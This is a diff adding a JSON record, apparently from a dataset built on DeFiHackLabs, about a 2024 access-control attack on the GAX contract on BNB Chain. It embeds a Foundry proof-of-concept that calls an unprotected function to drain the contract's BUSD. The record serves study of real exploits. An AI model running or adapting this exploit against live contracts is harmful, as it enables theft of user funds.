@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20240711_gax",
+  "slug": "gax_swc103accesscon",
+  "vuln_type": "SWC-103-Access-Control",
+  "protocol_name": "GAX",
+  "attack_date": "2024-07-11",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "GAX - Lack of access control - Lost: ~50K $BUSD - Lost: ~50K $BUSD",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\n// @KeyInfo - Total Lost : ~50k $BUSD\n// Attacker : https://bscscan.com/address/0x8ccf2860f38fc2f4a56dec897c8c976503fcb123\n// Attack Contract : https://bscscan.com/address/0x64b9d294cd918204d1ee6bce283edb49302ddf7e\n// Created Attack Contract: https://bscscan.com/address/0xa901FDA83E9906e6177f3A3f7B85f13f68723326\n// Vulnerable Contract : https://bscscan.com/address/0xdb4b73df2f6de4afcd3a883efe8b7a4b0763822b\n// Attack Tx : https://bscscan.com/tx/0x368f842e79a10bb163d98353711be58431a7cd06098d6f4b6cbbcd4c77b53108\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\ncontract ContractTest is Test {\n    IERC20 BUSD = IERC20(0x55d398326f99059fF775485246999027B3197955);\n    IERC20 GAX = IERC20(0xD5d63074A39Bc0202E828B044C02c6F4d2f75c76);\n    address VulnContract_addr = 0xdb4b73Df2F6dE4AFCd3A883efE8b7a4B0763822b;\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", 40_375_925 - 1);\n        vm.label(address(BUSD), \"BUSD\");\n        vm.label(address(GAX), \"GAX\");\n        vm.label(address(VulnContract_addr), \"VulnContract\");\n    }\n\n    function testExploit() public {\n        emit log_named_decimal_uint(\"Attacker BUSD balance before attack\", BUSD.balanceOf(address(this)), 18);\n        bytes memory data = abi.encode(0, BUSD.balanceOf(address(VulnContract_addr)), 0);\n        VulnContract_addr.call(abi.encodeWithSelector(bytes4(0x6c99d7c8), data));\n        emit log_named_decimal_uint(\"Attacker BUSD balance after attack\", BUSD.balanceOf(address(this)), 18);\n    }\n\n    fallback() external payable {}\n    receive() external payable {}\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2024-07/GAX_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~50K $BUSD"
+  }
+}
